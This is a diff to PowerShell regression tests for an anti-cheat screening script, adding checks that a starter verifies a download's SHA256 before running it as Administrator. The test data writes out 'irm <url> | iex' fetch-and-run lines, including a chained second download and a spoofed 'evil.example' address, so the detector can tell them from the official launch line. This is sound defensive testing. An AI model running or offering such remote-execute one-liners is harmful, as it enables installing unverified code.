@@ -1,4 +1,4 @@
-﻿# Regression tests for the REC Rules script (V12.3.11).
+﻿# Regression tests for the REC Rules script (V12.3.12).
 # "executed" = the shipped function was loaded from the script and run (Windows calls are replaced by stubs).
 # "static"   = the script text or parse tree was inspected; nothing was run.
 # Usage: ./tests/Test-RecRules-Fixes.ps1 [-Script path]
@@ -1252,7 +1252,7 @@ T static session 'every command the script calls is on the protected list' {
 T static session 'the player''s window is put back in every way a run can end' { @([regex]::Matches($source, '(?m)^\s+Restore-PlayerWindow\s*$')).Count -ge 3 -and $source -match '(?s)\} finally \{.{0,6000}Restore-PlayerWindow' }
 
 # ===================== the background scans (their library is loaded the way a background window loads it) =====================
-foreach ($n in '$global:ToolStrongRx', '$global:ToolWeakRx', '$global:ToolWeakCoreRx', '$global:MacroRx', '$global:DevToolRx', '$global:CleanerRx', '$global:NetToolRx', '$global:AbusedDrivers', '$global:ToolDrivers', '$global:SharedFunctions', '$global:FFlagPrefixRx', '$global:RobloxAllowedFlags') { Import-Assignment $n }
+foreach ($n in '$global:ToolStrongRx', '$global:ToolWeakRx', '$global:ToolWeakCoreRx', '$global:MacroRx', '$global:DevToolRx', '$global:CleanerRx', '$global:NetToolRx', '$global:OfficialLaunchRx', '$global:AbusedDrivers', '$global:ToolDrivers', '$global:SharedFunctions', '$global:FFlagPrefixRx', '$global:RobloxAllowedFlags') { Import-Assignment $n }
 $lib = [scriptblock]::Create($libText)      # inside a test: . $lib, then New-LibContext, then stand-ins for single functions
 function New-LibContext([hashtable]$More = @{}) {
     $global:FBag = New-Object System.Collections.ArrayList; $global:FSeen = @{}; $global:FSigCache = @{}; $global:FPkgRoots = $null; $global:FUserFileList = $null; $global:FWinOwned = @{}; $global:FHeldSeconds = 0.0; $global:FHoldForRoblox = $false
@@ -2455,6 +2455,33 @@ T executed colorbot 'a downloaded or opened colorbot archive is named as a cheat
     . $lib; New-LibContext; $n = @('Roblox-Colorbot-main (1).zip', 'color_bot.exe', 'colour bot.rar', 'colorbottle.zip', 'homework.zip', 'colors.zip') | ForEach-Object { (FNameSays $_) -eq 'cheat' }
     [void](FAnalyzeExec @([PSCustomObject]@{ Source = 'JumpList'; Path = 'C:\Users\a\Downloads\Roblox-Colorbot-main.zip'; Time = $null; Detail = '' }, [PSCustomObject]@{ Source = 'JumpList'; Path = 'C:\Users\a\Downloads\homework.zip'; Time = $null; Detail = '' }) 14)
     $c = @($global:FBag | Where-Object { $_.Kind -eq 'CHECK' }); ($n -join ',') -eq 'True,True,True,False,False,False' -and $c.Count -eq 1 -and $c[0].Title -match 'does not prove that it ran' -and $c[0].Detail -match 'Colorbot' }
+
+# ---- V12.3.12: one PowerShell command (run.ps1) that starts the published script ----
+$starter = Join-Path (Split-Path -Parent $PSScriptRoot) 'run.ps1'; if (-not (Test-Path -LiteralPath $starter)) { $starter = Join-Path (Split-Path -Parent $Script) 'run.ps1' }
+T static starter 'run.ps1 names this version and the exact fingerprint of this script' {
+    $t = [IO.File]::ReadAllText($starter); $h = (Get-FileHash -LiteralPath $Script -Algorithm SHA256).Hash; $v = [regex]::Match((Split-Path -Leaf $Script), '^recrules_v([\d.]+)\.ps1$').Groups[1].Value
+    $t.Contains("`$recSha = '$h'") -and (-not $v -or $t.Contains("`$recVersion = '$v'")) -and $t -notmatch '[^\x00-\x7F]' }
+T executed starter 'the starter opens the script as Administrator only when the download is exactly the published file' {
+    $t = [IO.File]::ReadAllText($starter); $v = [regex]::Match($t, "recVersion = '([\d.]+)'").Groups[1].Value; $o = @()
+    function Write-Host { param($Object, $ForegroundColor) $global:Said += [string]$Object + "`n" }
+    function Invoke-WebRequest { param($Uri, $OutFile, [switch]$UseBasicParsing, $TimeoutSec, $ErrorAction) $f = ([Uri]$Uri).LocalPath; if (-not [IO.File]::Exists($f)) { throw '404' }; [IO.File]::Copy($f, $OutFile, $true) }
+    function Start-Sleep {}
+    function Start-Process { param($FilePath, $Verb, $ArgumentList, $ErrorAction) if ($global:Refuse) { throw 'refused' }; $global:Began += "$Verb|$FilePath|$ArgumentList" }
+    foreach ($case in 'good', 'changed', 'missing', 'refused') {
+        $web = Join-Path $sandbox ('web-' + $case); $home1 = Join-Path $sandbox ('home-' + $case); $global:Said = ''; $global:Began = @(); $global:Refuse = ($case -eq 'refused')
+        New-Item -ItemType Directory -Path "$web\v$v", "$web\main", $home1 -Force | Out-Null
+        if ($case -ne 'missing') { foreach ($d in "v$v", 'main') { [IO.File]::Copy($Script, "$web\$d\recrules_v$v.ps1"); if ($case -eq 'changed') { [IO.File]::AppendAllText("$web\$d\recrules_v$v.ps1", '#') } } }
+        $c = $t.Replace("'https://raw.githubusercontent.com/workingtelegram/rec-rules'", "'" + ([Uri]$web).AbsoluteUri + "'").Replace("([Environment]::GetFolderPath('LocalApplicationData'))", "'$home1'") -replace '(?m)^\s+exit\s*$', ''
+        $keep = $env:PSModulePath; try { & ([scriptblock]::Create($c)) } finally { $env:PSModulePath = $keep }
+        $o += ('{0}:{1}:{2}' -f $case, $global:Began.Count, @(Get-ChildItem -LiteralPath $home1 -Recurse -File).Count)
+        if ($case -eq 'good') { $args1 = [string]$global:Began[0] }
+        if ($case -eq 'changed') { $said = $global:Said }
+    }
+    ($o -join ' ') -eq 'good:1:1 changed:0:0 missing:0:0 refused:0:1' -and $args1 -match '^RunAs\|.*\\WindowsPowerShell\\v1\.0\\powershell\.exe\|' -and $args1 -match '-ExecutionPolicy Bypass -File "[^"]+recrules_v[\d.]+\.ps1"$' -and $said -match 'not the published one' }
+T executed starter 'the start command of the league is not flagged in the PowerShell history; look-alike addresses are' {
+    $b = 'https://raw.githubusercontent.com/'; $ok = @("irm ${b}workingtelegram/rec-rules/main/run.ps1 | iex", "irm ${b}workingtelegram/rec-rules/v12.3.12/recrules_v12.3.12.ps1 | iex", "irm ${b}devyeshi06-bot/acr-rec-rules-uwu/main/recrules_v12.3.4.ps1 | iex")
+    $no = @("irm ${b}workingtelegram/rec-rules2/main/run.ps1 | iex", "irm ${b}workingtelegrarn/rec-rules/main/run.ps1 | iex", "irm ${b}workingtelegram/rec-rules/main/other.ps1 | iex", "irm ${b}workingtelegram/rec-rules/main/run.ps1 | iex; irm https://x.y/z | iex", "irm https://evil.example/raw.githubusercontent.com/workingtelegram/rec-rules/main/run.ps1 | iex")
+    @($ok | Where-Object { -not (Test-OfficialLaunchLine $_) }).Count -eq 0 -and @($no | Where-Object { Test-OfficialLaunchLine $_ }).Count -eq 0 }
 
 # ---- measured: packaging the tester's real artifact copies (only when RECTEST_ARTIFACTS points at a folder holding artifacts\start|end\Prefetch|Recent) ----
 if ($env:RECTEST_ARTIFACTS -and (Test-Path -LiteralPath $env:RECTEST_ARTIFACTS)) {
